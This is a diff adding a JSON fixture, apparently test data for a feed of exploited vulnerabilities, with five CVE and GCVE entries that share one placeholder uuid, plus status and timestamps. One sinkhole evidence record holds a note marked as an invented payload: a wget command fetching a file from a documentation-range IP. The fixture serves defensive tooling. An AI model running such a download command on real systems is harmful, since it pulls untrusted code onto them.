@@ -1,0 +1,129 @@
+{
+ "metadata": {
+  "count": 5,
+  "page": 1,
+  "per_page": 1000
+ },
+ "data": [
+  {
+   "uuid": "00000000-0000-4000-8000-000000000001",
+   "vulnerability": {
+    "vulnId": "CVE-2026-39813",
+    "altId": []
+   },
+   "gcve": {
+    "origin_uuid": "1a89b78e-f703-45f3-bb86-59eb712668bd",
+    "gna": 1
+   },
+   "status": {
+    "exploited": true,
+    "status_reason": "confirmed",
+    "status_updated_at": "2026-06-22T10:49:19+00:00"
+   },
+   "timestamps": {
+    "asserted_at": "2026-06-22T10:49:19+00:00",
+    "last_seen_at": "2026-06-22T10:49:19+00:00",
+    "first_seen_at": "2026-06-22T10:49:19+00:00"
+   },
+   "evidence": []
+  },
+  {
+   "uuid": "00000000-0000-4000-8000-000000000001",
+   "vulnerability": {
+    "vulnId": "CVE-2017-17215",
+    "altId": []
+   },
+   "gcve": {
+    "origin_uuid": "1a89b78e-f703-45f3-bb86-59eb712668bd",
+    "gna": 1
+   },
+   "status": {
+    "exploited": true,
+    "status_reason": "confirmed",
+    "status_updated_at": "2026-03-12T10:42:33+00:00"
+   },
+   "timestamps": {
+    "asserted_at": "2026-03-12T10:42:33+00:00",
+    "last_seen_at": "2026-03-12T10:42:33+00:00",
+    "first_seen_at": "2026-03-12T10:42:33+00:00"
+   },
+   "evidence": [
+    {
+     "type": "sinkhole",
+     "source": "cti-feed.circl.lu",
+     "signal": "in_the_wild_attempts",
+     "confidence": 1.0,
+     "details": {
+      "note": "INVENTED PAYLOAD wget http://192.0.2.1/x"
+     }
+    }
+   ]
+  },
+  {
+   "uuid": "00000000-0000-4000-8000-000000000001",
+   "vulnerability": {
+    "vulnId": "CVE-2025-59719",
+    "altId": []
+   },
+   "gcve": {
+    "origin_uuid": "1a89b78e-f703-45f3-bb86-59eb712668bd",
+    "gna": 1
+   },
+   "status": {
+    "exploited": true,
+    "status_reason": "confirmed",
+    "status_updated_at": "2026-01-20T00:00:00+00:00"
+   },
+   "timestamps": {
+    "asserted_at": "2026-01-20T00:00:00+00:00",
+    "last_seen_at": "2026-01-20T00:00:00+00:00",
+    "first_seen_at": "2026-01-20T00:00:00+00:00"
+   },
+   "evidence": []
+  },
+  {
+   "uuid": "00000000-0000-4000-8000-000000000001",
+   "vulnerability": {
+    "vulnId": "GCVE-1-2026-0020",
+    "altId": []
+   },
+   "gcve": {
+    "origin_uuid": "1a89b78e-f703-45f3-bb86-59eb712668bd",
+    "gna": 1
+   },
+   "status": {
+    "exploited": true,
+    "status_reason": "confirmed",
+    "status_updated_at": "2026-03-11T14:12:55+00:00"
+   },
+   "timestamps": {
+    "asserted_at": "2026-03-11T14:12:55+00:00",
+    "last_seen_at": "2026-03-11T14:12:55+00:00",
+    "first_seen_at": "2026-03-11T14:12:55+00:00"
+   },
+   "evidence": []
+  },
+  {
+   "uuid": "00000000-0000-4000-8000-000000000001",
+   "vulnerability": {
+    "vulnId": "CVE-2026-0001",
+    "altId": []
+   },
+   "gcve": {
+    "origin_uuid": "1a89b78e-f703-45f3-bb86-59eb712668bd",
+    "gna": 1
+   },
+   "status": {
+    "exploited": true,
+    "status_reason": "suspected",
+    "status_updated_at": "2026-03-11T14:12:55+00:00"
+   },
+   "timestamps": {
+    "asserted_at": "2026-03-11T14:12:55+00:00",
+    "last_seen_at": "2026-03-11T14:12:55+00:00",
+    "first_seen_at": "2026-03-11T14:12:55+00:00"
+   },
+   "evidence": []
+  }
+ ]
+}
